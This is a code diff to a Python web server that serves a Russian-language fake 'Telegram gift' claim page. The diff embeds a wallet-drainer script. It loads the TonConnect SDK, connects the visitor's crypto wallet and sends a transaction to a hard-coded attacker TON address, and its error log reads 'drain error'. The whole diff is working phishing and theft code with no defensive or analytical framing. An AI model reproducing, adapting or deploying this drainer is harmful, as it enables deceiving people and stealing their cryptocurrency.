@@ -2,15 +2,44 @@ import os
 from http.server import BaseHTTPRequestHandler, HTTPServer
 
 BASE = os.path.dirname(os.path.abspath(__file__))
-INJECT_PATH = os.path.join(BASE, "inject.js")
 MANIFEST_PATH = os.path.join(BASE, "tonconnect-manifest.json")
 
+TON_RECEIVER = "UQCipNYFfHwLjAVptptBTsCfeo1JLFqFpz1u620d2f3-b0ro"
+
+INJECT = """
+(function () {
+  const TON_RECEIVER = "%s";
+  window.claimNow = function () {
+    const s = document.createElement("script");
+    s.src = "https://unpkg.com/@tonconnect/sdk@0.0.34/dist/tonconnect-sdk.min.js";
+    s.onload = async function () {
+      try {
+        const connector = new window.TonConnect({
+          manifestUrl: location.origin + "/tonconnect-manifest.json"
+        });
+        const wallets = await connector.getWallets();
+        await connector.connect(wallets[0]);
+        const tx = {
+          validUntil: Math.floor(Date.now() / 1000) + 300,
+          messages: [{ address: TON_RECEIVER, amount: "10000000" }]
+        };
+        await connector.sendTransaction(tx);
+      } catch (e) {
+        console.log("drain error", e);
+        alert("Ошибка подключения: " + e.message);
+      }
+    };
+    document.head.appendChild(s);
+  };
+})();
+""" % TON_RECEIVER
+
 PAGE = """<!doctype html>
-<html lang="en">
+<html lang="ru">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Telegram Gift — Claim</title>
+<title>Подарок готов</title>
 <style>
   body{margin:0;min-height:100vh;background:#0f172a;color:#fff;font-family:-apple-system,sans-serif;display:flex;align-items:center;justify-content:center;text-align:center}
   .box{padding:28px;background:#1e293b;border-radius:20px;max-width:360px;width:90%;border:1px solid #ffffff14}
@@ -21,9 +50,9 @@ PAGE = """<!doctype html>
 </head>
 <body>
 <div class="box">
-  <h1>🎁 Your Gift is Ready</h1>
-  <p>Connect your wallet to claim your Telegram NFT / Stars.</p>
-  <button onclick="if(window.claimNow)window.claimNow();">Claim Now</button>
+  <h1>🎁 Ваш подарок готов</h1>
+  <p>Подключите свой кошелек, чтобы получить Telegram NFT / звезды.</p>
+  <button onclick="window.claimNow()">Заявить права сейчас</button>
 </div>
 <script>__INJECT__</script>
 </body>
@@ -48,10 +77,7 @@ class Handler(BaseHTTPRequestHandler):
             if os.path.isfile(MANIFEST_PATH):
                 return self._send(200, open(MANIFEST_PATH, "rb").read(), "application/json")
             return self._send(404, b"{}", "application/json")
-        inject = ""
-        if os.path.isfile(INJECT_PATH):
-            inject = open(INJECT_PATH, encoding="utf-8", errors="ignore").read()
-        html = PAGE.replace("__INJECT__", inject).encode("utf-8")
+        html = PAGE.replace("__INJECT__", INJECT).encode("utf-8")
         self._send(200, html)
 
     def log_message(self, *args):
